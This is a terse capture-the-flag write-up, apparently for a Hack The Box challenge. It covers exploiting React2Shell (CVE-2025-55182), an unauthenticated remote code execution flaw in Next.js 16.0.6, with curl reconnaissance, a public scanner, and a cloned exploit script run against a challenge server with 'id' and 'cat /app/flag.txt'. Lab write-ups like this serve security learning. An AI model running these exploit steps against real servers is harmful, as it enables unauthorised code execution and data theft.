@@ -1,0 +1,101 @@
+React2Shell, a critical unauthenticated RCE in React Server Components (RSC), tracked as CVE-2025-55182.
+
+web application can be vulnerable because of the framework and server-side component implementation it uses
+even when its visible interface contains no obvious vulnerable functionality.
+
+inspected the project structure:
+# find challenge -type f | sort
+
+The important files included:
+challenge/
+├── app/
+│   ├── globals.css
+│   ├── layout.tsx
+│   └── page.tsx
+├── flag.txt
+├── next.config.mjs
+└── package.json
+
+appl built using Next.js and React.
+
+The Dockerfile showed that the application would run inside a Node.js container and flag at /app/flag.txt
+
+built docker image:
+# docker build -t reactoops .
+start container
+# docker run -p 1337:1337 --rm --name web_reactoops reactoops
+start
+# http://localhost:1337
+
+Initial reconnaissance 
+how homepage respond to HTTP requests.
+# curl -i http://localhost:1337
+we get 
+HTTP/1.1 200 OK
+X-Powered-By: Next.js
+Content-Type: text/html; charset=utf-8             hence next.js used 
+
+normal post was not allowed     #  curl -i -X POST http://localhost:1337/
+HTTP/1.1 405 Method Not Allowed
+Allow: GET
+Allow: HEAD
+
+important distinction
+React2Shell does not depend on submitting an ordinary form to the homepage.
+The vulnerability concerns how the server processes specially crafted React Server Components (RSC) requests.
+
+Examining the application source code
+to identify the framework and look for potentially interesting server-side functionality.
+
+checked the package configuration:
+# cat challenge/package.json
+ important dependencies were:
+{
+  "dependencies": {
+    "next": "16.0.6",
+    "react": "^19",
+    "react-dom": "^19"
+  }
+
+Next.js configuration also revealed:
+const nextConfig = {
+  output: 'standalone'
+};
+export default nextConfig;
+The application was using Next.js 16 with the App Router structure.
+
+I then searched for explicit Server Actions and API routes:
+# grep -RniE '"use server"|createServerReference|server action|route.ts|api/' challenge/app
+
+UNTILL NOW NO OBVIOUS APP LEVEL FUNCTIONALITY TO EXPLOIT 
+HOWEVER THE VULN affects the underlying React Server Components implementation.
+# important discovery next@16.0.6
+ 
+React2shell is tracked as   CVE-2025-55182
+the vuln involves insecure deserialization in the React Flight protocol.
+React processes specially formatted data sent through Server Function requests.
+A flaw in how this data is decoded can allow attacker-controlled input to influence server-side execution.
+
+IMPACT allows attacker exploit no authhentication  CVSS 10.00
+
+Using the Assetnote React2Shell scanner
+# cd /tmp
+# git clone https://github.com/assetnote/react2shell-scanner
+# cd react2shell-scanner 
+# python3 -m venv .venv
+# source .venv/bin/activate
+pip install -r requirements.txt
+tested the local appl
+python3 scanner.py -u http://127.0.0.1:1337
+        reported vuln
+server could be made to execute OS command through vuln request-processing path.
+
+python3 scanner.py -u http://154.57.164.70:42168/
+cd /tmp
+git clone https://github.com/freeqaz/react2shell.git
+cd react2shell
+chmod +x exploit-redirect.sh
+./exploit-redirect.sh http://154.57.164.70:42168 "id"
+./exploit-redirect.sh http://154.57.164.70:42168 "cat /app/flag.txt"
+
+HTB{jus7_1n_c4s3_y0u_m1ss3d_r34ct2sh3ll___cr1t1c4l_un4uth3nt1c4t3d_RCE_1n_R34ct___CVE-2025-55182}
